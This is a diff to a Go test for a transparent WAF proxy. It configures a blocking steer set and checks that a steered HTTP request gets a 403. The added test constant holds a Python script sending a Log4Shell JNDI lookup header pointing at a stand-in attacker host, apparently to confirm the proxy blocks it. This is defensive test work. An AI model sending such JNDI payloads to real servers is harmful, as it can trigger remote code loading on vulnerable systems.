@@ -501,6 +501,7 @@ type wafRecorder struct {
 	net.Listener
 	mu      sync.Mutex
 	accepts []wafAccept
+	proxy   *waf.Server
 }
 
 func (r *wafRecorder) Accept() (net.Conn, error) {
@@ -527,10 +528,24 @@ func startWAFProxy(t *testing.T) *wafRecorder {
 	if err != nil {
 		t.Fatalf("NewTransparentListener: %v", err)
 	}
-	rec := &wafRecorder{Listener: ln}
+	set, err := waf.NewSteerSet(&pb.WafSteerSet{HostArmed: true, Tenants: []*pb.WafSteerTenant{{
+		Policy: &pb.TenantWafPolicy{
+			Tenant:           "waf-steer",
+			Mode:             pb.WafMode_WAF_MODE_BLOCK,
+			IntraTenantPorts: []uint32{wafFlaggedPort},
+		},
+		Addresses: []string{wafClientIP, wafServerIP},
+	}}})
+	if err != nil {
+		t.Fatalf("NewSteerSet: %v", err)
+	}
+	rec := &wafRecorder{Listener: ln, proxy: &waf.Server{}}
+	if err := rec.proxy.SetSteerSet(set); err != nil {
+		t.Fatalf("SetSteerSet: %v", err)
+	}
 	ctx, cancel := context.WithCancel(context.Background())
 	done := make(chan error, 1)
-	go func() { done <- (&waf.TransparentProxy{}).Serve(ctx, rec) }()
+	go func() { done <- rec.proxy.Serve(ctx, rec) }()
 	t.Cleanup(func() {
 		cancel()
 		if err := <-done; err != nil {
@@ -656,4 +671,23 @@ func runWAFSteer(t *testing.T, mech wafMechanism, bridgeNetfilter, wantDelivered
 	if n := steer.diverted(); n != diverted {
 		t.Fatalf("other port while flagged: diverted count moved %d -> %d", diverted, n)
 	}
+
+	// The payload above is not HTTP, so the proxy passed it through. An HTTP
+	// request over the same steered path is inspected: the address and port it
+	// is matched on come from the real transparent socket.
+	out, err := exec.Command("ip", "netns", "exec", wafClientNS, "python3", "-c", wafAttackScript, // #nosec G204 -- fixed argv, constant script
+		wafServerIP, strconv.Itoa(wafFlaggedPort)).CombinedOutput()
+	if err != nil || !strings.HasPrefix(string(out), "HTTP/1.1 403") {
+		t.Fatalf("steered Log4Shell request: %q %v, want a 403 from the proxy", out, err)
+	}
+	if s := proxy.proxy.Stats(); s.NonHTTPPassthrough != 1 || s.Blocked != 1 {
+		t.Fatalf("proxy stats = %+v, want 1 non-HTTP passthrough and 1 block", s)
+	}
 }
+
+const wafAttackScript = `
+import socket, sys
+c = socket.create_connection((sys.argv[1], int(sys.argv[2])), timeout=10)
+c.sendall(b"GET / HTTP/1.1\r\nHost: app.example.com\r\nUser-Agent: t\r\nX-Api-Version: ${jndi:ldap://attacker.example.com/a}\r\n\r\n")
+print(c.recv(4096).decode().split("\r\n")[0])
+`
